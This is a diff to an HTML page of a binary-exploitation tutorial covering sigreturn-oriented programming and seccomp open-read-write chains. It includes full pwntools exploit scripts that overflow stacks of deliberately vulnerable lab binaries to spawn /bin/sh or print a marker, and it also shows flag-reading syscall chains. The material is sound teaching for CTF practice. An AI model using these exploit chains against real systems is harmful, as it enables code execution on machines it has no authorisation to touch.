@@ -36,7 +36,7 @@
     <aside class="sidebar" id="sidebar" aria-label="Tutorial navigation">
       <label class="nav-filter-label" for="nav-filter">Find a page</label>
       <input class="nav-filter" id="nav-filter" type="search" placeholder="Filter topics…" autocomplete="off">
-      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span></a><a class="nav-link" href="format-string.html"><span>Format strings</span></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span></a><a class="nav-link active" href="advanced.html" aria-current="page"><span>SROP &amp; seccomp</span></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
+      <nav><section class="nav-group"><h2>Start here</h2><a class="nav-link" href="index.html"><span>Pwnology</span></a></section><section class="nav-group"><h2>Chapters</h2><a class="nav-link" href="foundations.html"><span>Binary foundations</span><small>Chapter 1</small></a><a class="nav-link" href="stack.html"><span>Stack corruption &amp; ROP</span><small>Chapter 2</small></a><a class="nav-link" href="format-string.html"><span>Format strings</span><small>Chapter 3</small></a><a class="nav-link" href="heap.html"><span>Heap exploitation</span><small>Chapter 4</small></a><a class="nav-link active" href="advanced.html" aria-current="page"><span>SROP &amp; seccomp</span><small>Chapter 5</small></a></section><section class="nav-group"><h2>Practice</h2><a class="nav-link" href="workshop.html"><span>Interactive workshop</span><small>Practice</small></a><a class="nav-link" href="capstone.html"><span>Capstone: stripped PIE</span><small>Capstone</small></a></section><section class="nav-group"><h2>Field guides</h2><a class="nav-link" href="tips-tricks.html"><span>Practical tips &amp; tricks</span></a><a class="nav-link" href="x86-on-arm.html"><span>x86 pwn on ARM Linux</span></a></section><section class="nav-group"><h2>Reference</h2><a class="nav-link" href="pwntools.html"><span>Pwntools cheatsheet</span></a><a class="nav-link" href="pwndbg.html"><span>Pwndbg cheatsheet</span></a></section></nav>
       <div class="sidebar-note"><strong>Stuck on a crash?</strong><br>Open the chapter, inspect the target, then ask for a hint.</div>
     </aside>
     <main class="content" id="content">
@@ -73,10 +73,12 @@
 <span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="n">valid_stack</span>
 </code></pre></div>
 
-<h3 id="why-the-lab-uses-a-second-read">Why the lab uses a second read<a class="headerlink" href="#why-the-lab-uses-a-second-read" title="Permanent link">&para;</a></h3>
-<p><code>labs/src/srop.S</code> is a tiny static binary with these guaranteed gadgets:</p>
-<div class="highlight"><pre><span></span><code><span class="nl">pop_rax_ret:</span><span class="w">  </span><span class="nf">pop</span><span class="w"> </span><span class="no">rax</span><span class="w"> </span><span class="c1">; ret</span>
-<span class="nl">syscall_ret:</span><span class="w">  </span><span class="nf">syscall</span><span class="w"> </span><span class="c1">; ret</span>
+<h3 id="how-the-lab-stages-an-exact-15-byte-read">How the lab stages an exact 15-byte read<a class="headerlink" href="#how-the-lab-stages-an-exact-15-byte-read" title="Permanent link">&para;</a></h3>
+<p><code>labs/src/srop.S</code> is a tiny static binary with these guaranteed gadgets and protocol helpers:</p>
+<div class="highlight"><pre><span></span><code><span class="nl">pop_rax_ret:</span><span class="w">        </span><span class="nf">pop</span><span class="w"> </span><span class="no">rax</span><span class="w"> </span><span class="c1">; ret</span>
+<span class="nl">syscall_ret:</span><span class="w">        </span><span class="nf">syscall</span><span class="w"> </span><span class="c1">; ret</span>
+<span class="nl">stage_ready:</span><span class="w">        </span><span class="nf">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="err">"</span><span class="no">SROP</span><span class="w"> </span><span class="no">ready</span><span class="p">:</span><span class="err">"</span><span class="p">,</span><span class="w"> </span><span class="mi">11</span><span class="p">)</span><span class="w"> </span><span class="c1">; restore read arguments ; ret</span>
+<span class="nl">syscall_write_exit:</span><span class="w"> </span><span class="nf">syscall</span><span class="w"> </span><span class="c1">; exit(0)</span>
 </code></pre></div>
 
 <p>Its vulnerable <code>read</code> leaves:</p>
@@ -86,27 +88,28 @@
 <p>The chain is:</p>
 <div class="highlight"><pre><span></span><code><span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
     <span class="mh">0x80</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">stage_ready</span><span class="p">,</span>  <span class="c1"># Acknowledge the overflow; preserve the read arguments.</span>
         <span class="n">pop_rax</span><span class="p">,</span>
-        <span class="mi">0</span><span class="p">,</span>          <span class="c1"># SYS_read</span>
-        <span class="n">syscall</span><span class="p">,</span>    <span class="c1"># read(0, old RSI, old RDX)</span>
-        <span class="n">syscall</span><span class="p">,</span>    <span class="c1"># After read returns 15, invoke rt_sigreturn.</span>
+        <span class="mi">0</span><span class="p">,</span>            <span class="c1"># SYS_read</span>
+        <span class="n">syscall</span><span class="p">,</span>      <span class="c1"># read(0, old RSI, old RDX)</span>
+        <span class="n">syscall</span><span class="p">,</span>      <span class="c1"># After read returns 15, invoke rt_sigreturn.</span>
         <span class="nb">bytes</span><span class="p">(</span><span class="n">frame</span><span class="p">),</span>
     <span class="p">]</span>
 <span class="p">})</span>
 </code></pre></div>
 
-<p>The first <code>syscall</code> performs another read. Sending exactly 15 bytes makes it return <code>RAX=15</code>; the gadget's <code>ret</code> enters the second <code>syscall</code>, and the frame begins at the current <code>RSP</code>.</p>
-<p>The frame sets:</p>
-<div class="highlight"><pre><span></span><code><span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">binsh</span>  <span class="c1"># &#39;/bin/sh&#39; is stored in the binary.</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>              <span class="c1"># Successful execve never returns to this stack.</span>
+<p>The solver waits for <code>SROP ready:</code> before sending the 15 staging bytes. They therefore cannot be consumed by the original overflowing read, and no shell command is queued behind them to make the second read return more than 15. This protocol handshake, rather than a sleep, separates the pipe reads. The first <code>syscall</code> returns <code>RAX=15</code>; its <code>ret</code> enters the second <code>syscall</code>, and the frame begins at the current <code>RSP</code>.</p>
+<p>For a deterministic target-visible assertion, this lab's frame performs <code>write(1, "SROP_OK\n", 8)</code> and then exits instead of starting an interactive shell:</p>
+<div class="highlight"><pre><span></span><code><span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_write</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="mi">1</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">srop_ok</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="sa">b</span><span class="s1">'SROP_OK</span><span class="se">\n</span><span class="s1">'</span><span class="p">)</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">syscall_write_exit</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>              <span class="c1"># The target exits without returning to this stack.</span>
 </code></pre></div>
 
 <h3 id="full-pwntools-implementation">Full pwntools implementation<a class="headerlink" href="#full-pwntools-implementation" title="Permanent link">&para;</a></h3>
-<p><code>context.binary</code> selects the amd64 frame layout. <code>constants.SYS_execve</code> and <code>constants.SYS_rt_sigreturn</code> provide syscall numbers, <code>bytes(frame)</code> serializes the frame into the kernel's expected format, and <code>flat</code> packs everything into the overflow.</p>
+<p><code>context.binary</code> selects the amd64 frame layout. The general example above uses <code>constants.SYS_execve</code>, while this asserted lab uses <code>constants.SYS_write</code>; <code>constants.SYS_rt_sigreturn</code> is available when a chain needs the number explicitly. <code>bytes(frame)</code> serializes the frame into the kernel's expected format, and <code>flat</code> packs everything into the overflow.</p>
 <p>Build the lab, then run this complete script or <code>labs/exploits/srop.py</code>:</p>
 <div class="highlight"><pre><span></span><code>make<span class="w"> </span>-C<span class="w"> </span>labs<span class="w"> </span>bin/srop
 </code></pre></div>
@@ -114,22 +117,24 @@
 <div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
 <span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
 
-<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./labs/bin/srop&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./labs/bin/srop'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
 
+<span class="n">stage_ready</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">stage_ready</span>
 <span class="n">pop_rax</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">pop_rax_ret</span>
 <span class="n">syscall</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">syscall_ret</span>
 
 <span class="n">frame</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_execve</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">binsh</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="mi">0</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="mi">0</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">syscall</span>
-<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>  <span class="c1"># Successful execve does not return to the old stack.</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rax</span> <span class="o">=</span> <span class="n">constants</span><span class="o">.</span><span class="n">SYS_write</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdi</span> <span class="o">=</span> <span class="mi">1</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsi</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">srop_ok</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rdx</span> <span class="o">=</span> <span class="nb">len</span><span class="p">(</span><span class="sa">b</span><span class="s1">'SROP_OK</span><span class="se">\n</span><span class="s1">'</span><span class="p">)</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rip</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">syscall_write_exit</span>
+<span class="n">frame</span><span class="o">.</span><span class="n">rsp</span> <span class="o">=</span> <span class="mi">0</span>  <span class="c1"># The target exits after the write and never uses this stack.</span>
 
 <span class="n">payload</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
     <span class="mh">0x80</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">stage_ready</span><span class="p">,</span>
         <span class="n">pop_rax</span><span class="p">,</span>
         <span class="mi">0</span><span class="p">,</span>          <span class="c1"># First syscall: read(0, old RSI, old RDX).</span>
         <span class="n">syscall</span><span class="p">,</span>
@@ -138,23 +143,26 @@
     <span class="p">]</span>
 <span class="p">})</span>
 
-<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;SROP input:&#39;</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
-<span class="n">sleep</span><span class="p">(</span><span class="mf">0.2</span><span class="p">)</span>             <span class="c1"># Keep the two pipe reads separate.</span>
-<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;A&#39;</span> <span class="o">*</span> <span class="mi">15</span><span class="p">)</span>      <span class="c1"># read returns 15, selecting rt_sigreturn.</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;echo SROP_OK; exit&#39;</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">sendafter</span><span class="p">(</span><span class="sa">b</span><span class="s1">'SROP input:'</span><span class="p">,</span> <span class="n">payload</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">'SROP ready:'</span><span class="p">)</span>  <span class="c1"># The overflowing read has now returned.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="sa">b</span><span class="s1">'A'</span> <span class="o">*</span> <span class="mi">15</span><span class="p">)</span>            <span class="c1"># Nothing else is queued for this read.</span>
 
 <span class="n">output</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">3</span><span class="p">)</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">&#39;&#39;</span><span class="p">)</span>
-<span class="k">assert</span> <span class="sa">b</span><span class="s1">&#39;SROP_OK&#39;</span> <span class="ow">in</span> <span class="n">output</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">'latin-1'</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">''</span><span class="p">)</span>
+<span class="k">assert</span> <span class="sa">b</span><span class="s1">'SROP_OK'</span> <span class="ow">in</span> <span class="n">output</span>
 </code></pre></div>
 
-<p>The first read overflow returns to <code>pop_rax</code>. The next <code>syscall</code> performs a second read; its 15-byte result selects <code>rt_sigreturn</code>. The second <code>syscall</code> then loads <code>frame</code>, whose restored <code>RIP</code> reaches the same syscall instruction with <code>RAX=SYS_execve</code>.</p>
+<p>The overflow returns to <code>stage_ready</code>, whose marker provides a deterministic input boundary. After the solver sends 15 bytes, the next <code>syscall</code> performs the second read and its return value selects <code>rt_sigreturn</code>. The second <code>syscall</code> loads <code>frame</code>; restored registers emit the target's own <code>SROP_OK</code> marker, and <code>syscall_write_exit</code> terminates the process. The assertion therefore proves execution of the forged frame without relying on shell timing.</p>
 <h3 id="chaining-two-sigreturns-with-a-c-target">Chaining two sigreturns with a C target<a class="headerlink" href="#chaining-two-sigreturns-with-a-c-target" title="Permanent link">&para;</a></h3>
-<p>The next binary has only one custom gadget and no embedded <code>/bin/sh</code> string. The first frame reads a second payload into a known writable address; the second frame executes the string staged there.</p>
+<p>The next binary has only one custom ROP gadget and no embedded <code>/bin/sh</code> string. A small helper emits a staging marker; the first frame reads a second payload into a known writable address, and the second frame executes the string staged there.</p>
 <div class="highlight"><pre><span></span><code><span class="cp">#include</span><span class="w"> </span><span class="cpf">&lt;unistd.h&gt;</span>
 
 <span class="kt">int</span><span class="w"> </span><span class="nf">gadget</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
-<span class="w">    </span><span class="k">asm</span><span class="p">(</span><span class="s">&quot;pop %rax; syscall; ret&quot;</span><span class="p">);</span>
+<span class="w">    </span><span class="k">asm</span><span class="p">(</span><span class="s">"pop %rax; syscall; ret"</span><span class="p">);</span>
+<span class="p">}</span>
+
+<span class="kt">void</span><span class="w"> </span><span class="nf">stage_ready</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
+<span class="w">    </span><span class="n">write</span><span class="p">(</span><span class="mi">1</span><span class="p">,</span><span class="w"> </span><span class="s">"STAGE2</span><span class="se">\n</span><span class="s">"</span><span class="p">,</span><span class="w"> </span><span class="mi">7</span><span class="p">);</span>
 <span class="p">}</span>
 
 <span class="kt">int</span><span class="w"> </span><span class="nf">main</span><span class="p">(</span><span class="kt">void</span><span class="p">)</span><span class="w"> </span><span class="p">{</span>
@@ -171,13 +179,13 @@
 <div class="highlight"><pre><span></span><code><span class="ch">#!/usr/bin/env python3</span>
 <span class="kn">from</span><span class="w"> </span><span class="nn">pwn</span><span class="w"> </span><span class="kn">import</span> <span class="o">*</span>
 
-<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">&#39;./srop&#39;</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
+<span class="n">context</span><span class="o">.</span><span class="n">binary</span> <span class="o">=</span> <span class="n">elf</span> <span class="o">=</span> <span class="n">ELF</span><span class="p">(</span><span class="s1">'./srop'</span><span class="p">,</span> <span class="n">checksec</span><span class="o">=</span><span class="kc">False</span><span class="p">)</span>
 <span class="n">io</span> <span class="o">=</span> <span class="n">process</span><span class="p">(</span><span class="n">elf</span><span class="o">.</span><span class="n">path</span><span class="p">)</span>
 <span class="n">rop</span> <span class="o">=</span> <span class="n">ROP</span><span class="p">(</span><span class="n">elf</span><span class="p">)</span>
 
 <span class="c1"># Do not use elf.sym.gadget: that points to the compiler-generated prologue.</span>
-<span class="n">sigreturn</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;pop rax&#39;</span><span class="p">,</span> <span class="s1">&#39;syscall&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
-<span class="n">syscall_ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">&#39;syscall&#39;</span><span class="p">,</span> <span class="s1">&#39;ret&#39;</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">sigreturn</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'pop rax'</span><span class="p">,</span> <span class="s1">'syscall'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
+<span class="n">syscall_ret</span> <span class="o">=</span> <span class="n">rop</span><span class="o">.</span><span class="n">find_gadget</span><span class="p">([</span><span class="s1">'syscall'</span><span class="p">,</span> <span class="s1">'ret'</span><span class="p">])</span><span class="o">.</span><span class="n">address</span>
 
 <span class="n">stage</span> <span class="o">=</span> <span class="n">elf</span><span class="o">.</span><span class="n">bss</span><span class="p">()</span>
 <span class="n">bin_sh</span> <span class="o">=</span> <span class="n">stage</span> <span class="o">+</span> <span class="mh">0x100</span>
@@ -196,13 +204,13 @@
 <span class="c1"># NUL filler is raw input padding; read does not treat it as a terminator.</span>
 <span class="c1"># At fake_stack, ret enters another trigger and loads frame 2.</span>
 <span class="n">stage2</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
-    <span class="mh">0x100</span><span class="p">:</span> <span class="sa">b</span><span class="s1">&#39;/bin/sh</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">,</span>
+    <span class="mh">0x100</span><span class="p">:</span> <span class="sa">b</span><span class="s1">'/bin/sh</span><span class="se">\0</span><span class="s1">'</span><span class="p">,</span>
     <span class="mh">0x800</span><span class="p">:</span> <span class="p">[</span>
         <span class="n">sigreturn</span><span class="p">,</span>
         <span class="n">constants</span><span class="o">.</span><span class="n">SYS_rt_sigreturn</span><span class="p">,</span>
         <span class="nb">bytes</span><span class="p">(</span><span class="n">frame2</span><span class="p">),</span>
     <span class="p">],</span>
-<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">&#39;</span><span class="se">\0</span><span class="s1">&#39;</span><span class="p">)</span>
+<span class="p">},</span> <span class="n">filler</span><span class="o">=</span><span class="sa">b</span><span class="s1">'</span><span class="se">\0</span><span class="s1">'</span><span class="p">)</span>
 
 <span class="c1"># Frame 1 stages all of stage2 in known writable memory.</span>
 <span class="n">frame1</span> <span class="o">=</span> <span class="n">SigreturnFrame</span><span class="p">()</span>
@@ -215,30 +223,31 @@
 
 <span class="n">stage1</span> <span class="o">=</span> <span class="n">flat</span><span class="p">({</span>
     <span class="n">offset</span><span class="p">:</span> <span class="p">[</span>
+        <span class="n">elf</span><span class="o">.</span><span class="n">sym</span><span class="o">.</span><span class="n">stage_ready</span><span class="p">,</span>
         <span class="n">sigreturn</span><span class="p">,</span>
         <span class="n">constants</span><span class="o">.</span><span class="n">SYS_rt_sigreturn</span><span class="p">,</span>
         <span class="nb">bytes</span><span class="p">(</span><span class="n">frame1</span><span class="p">),</span>
     <span class="p">]</span>
 <span class="p">})</span>
 
-<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage1</span><span class="p">)</span>         <span class="c1"># Satisfy main&#39;s original stack read.</span>
-<span class="n">sleep</span><span class="p">(</span><span class="mf">0.2</span><span class="p">)</span>             <span class="c1"># Do not let that read consume part of stage2.</span>
-<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage2</span><span class="p">)</span>         <span class="c1"># frame1&#39;s read copies this into .bss.</span>
-<span class="n">io</span><span class="o">.</span><span class="n">sendline</span><span class="p">(</span><span class="sa">b</span><span class="s1">&#39;echo SROP_OK; exit&#39;</span><span class="p">)</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage1</span><span class="p">)</span>                 <span class="c1"># Satisfy main's original stack read.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">recvuntil</span><span class="p">(</span><span class="sa">b</span><span class="s1">'STAGE2</span><span class="se">\n</span><span class="s1">'</span><span class="p">)</span>       <span class="c1"># stage_ready proves that read has returned.</span>
+<span class="n">io</span><span class="o">.</span><span class="n">send</span><span class="p">(</span><span class="n">stage2</span> <span class="o">+</span> <span class="sa">b</span><span class="s1">'echo SROP_OK; exit</span><span class="se">\n</span><span class="s1">'</span><span class="p">)</span>
+<span class="c1"># frame1's bounded read consumes exactly stage2; the shell command remains queued.</span>
 
 <span class="n">output</span> <span class="o">=</span> <span class="n">io</span><span class="o">.</span><span class="n">recvall</span><span class="p">(</span><span class="n">timeout</span><span class="o">=</span><span class="mi">3</span><span class="p">)</span>
-<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">&#39;latin-1&#39;</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">&#39;&#39;</span><span class="p">)</span>
-<span class="k">assert</span> <span class="sa">b</span><span class="s1">&#39;SROP_OK&#39;</span> <span class="ow">in</span> <span class="n">output</span>
+<span class="nb">print</span><span class="p">(</span><span class="n">output</span><span class="o">.</span><span class="n">decode</span><span class="p">(</span><span class="s1">'latin-1'</span><span class="p">),</span> <span class="n">end</span><span class="o">=</span><span class="s1">''</span><span class="p">)</span>
+<span class="k">assert</span> <span class="sa">b</span><span class="s1">'SROP_OK'</span> <span class="ow">in</span> <span class="n">output</span>
 </code></pre></div>
 
 <p>The two-frame connection is:</p>
 <ol>
-<li>The overflow uses <code>sigreturn</code> with <code>RAX=15</code> to load frame 1.</li>
+<li>The overflow enters <code>stage_ready</code>, which emits its marker and returns to <code>sigreturn</code>; the trigger sets <code>RAX=15</code> and loads frame 1.</li>
 <li>Frame 1 performs <code>read(0, stage, len(stage2))</code>. Its restored <code>RSP=fake_stack</code> pivots the stack into <code>.bss</code>.</li>
 <li>After <code>read</code>, <code>syscall_ret</code>'s <code>ret</code> reads <code>sigreturn</code> from <code>fake_stack</code>. The trigger sets <code>RAX=15</code> and loads frame 2.</li>
-<li>Frame 2 sets <code>RDI=bin_sh</code> and <code>RAX=SYS_execve</code>, then executes <code>/bin/sh</code>.</li>
+<li>Frame 2 sets <code>RDI=bin_sh</code> and <code>RAX=SYS_execve</code>, then executes <code>/bin/sh</code>, which reads the already-queued marker command.</li>
 </ol>
-<p>The <code>0x100</code> and <code>0x800</code> offsets are layout choices, not constants required by SROP. Keep the structures separate and confirm that the entire region is writable with pwndbg's <code>vmmap</code>. Verify the saved-RIP offset for the actual compiler build. On a remote target, replace the sleep with protocol-based staging when prompts or markers are available.</p>
+<p>The <code>0x100</code> and <code>0x800</code> offsets are layout choices, not constants required by SROP. Keep the structures separate and confirm that the entire region is writable with pwndbg's <code>vmmap</code>. Verify the saved-RIP offset for the actual compiler build. The readiness marker works for a remote tube too: wait for it before sending stage 2, then send stage 2 and any final shell input together so the bounded staging read cannot consume the shell input.</p>
 <h3 id="when-srop-is-useful">When SROP is useful<a class="headerlink" href="#when-srop-is-useful" title="Permanent link">&para;</a></h3>
 <ul>
 <li>Very few gadgets exist.</li>
@@ -249,7 +258,7 @@
 <p>If a seccomp filter blocks <code>rt_sigreturn</code> or the final syscall, the chain fails regardless of frame correctness.</p>
 <h2 id="52-orw-read-the-flag-when-execve-is-blocked">5.2 ORW: read the flag when execve is blocked<a class="headerlink" href="#52-orw-read-the-flag-when-execve-is-blocked" title="Permanent link">&para;</a></h2>
 <p>CTF seccomp policies often allow only <code>open</code>, <code>read</code>, and <code>write</code> (or their variants). Instead of spawning a shell:</p>
-<div class="highlight"><pre><span></span><code>fd = open(&#39;./flag&#39;, O_RDONLY)
+<div class="highlight"><pre><span></span><code>fd = open('./flag', O_RDONLY)
 n  = read(fd, buffer, 0x100)
 write(1, buffer, n)
 </code></pre></div>
@@ -289,30 +298,32 @@ write(1, buffer, n)
 </tr>
 </tbody>
 </table>
-<p>A direct ROP version calls libc functions instead:</p>
-<div class="highlight"><pre><span></span><code><span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;open&#39;</span><span class="p">,</span> <span class="p">[</span><span class="n">path</span><span class="p">,</span> <span class="mi">0</span><span class="p">])</span>
-<span class="c1"># If open&#39;s return value cannot be moved into RDI, assume a deterministic fd</span>
+<p>A direct ROP version can call libc functions instead:</p>
+<div class="highlight"><pre><span></span><code><span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">'open'</span><span class="p">,</span> <span class="p">[</span><span class="n">path</span><span class="p">,</span> <span class="mi">0</span><span class="p">])</span>
+<span class="c1"># If open's return value cannot be moved into RDI, assume a deterministic fd</span>
 <span class="c1"># only when the process model proves it; otherwise use a suitable gadget.</span>
-<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;read&#39;</span><span class="p">,</span> <span class="p">[</span><span class="mi">3</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
-<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">&#39;write&#39;</span><span class="p">,</span> <span class="p">[</span><span class="mi">1</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">'read'</span><span class="p">,</span> <span class="p">[</span><span class="mi">3</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
+<span class="n">rop</span><span class="o">.</span><span class="n">call</span><span class="p">(</span><span class="s1">'write'</span><span class="p">,</span> <span class="p">[</span><span class="mi">1</span><span class="p">,</span> <span class="n">writable_buf</span><span class="p">,</span> <span class="mh">0x100</span><span class="p">])</span>
 </code></pre></div>
 
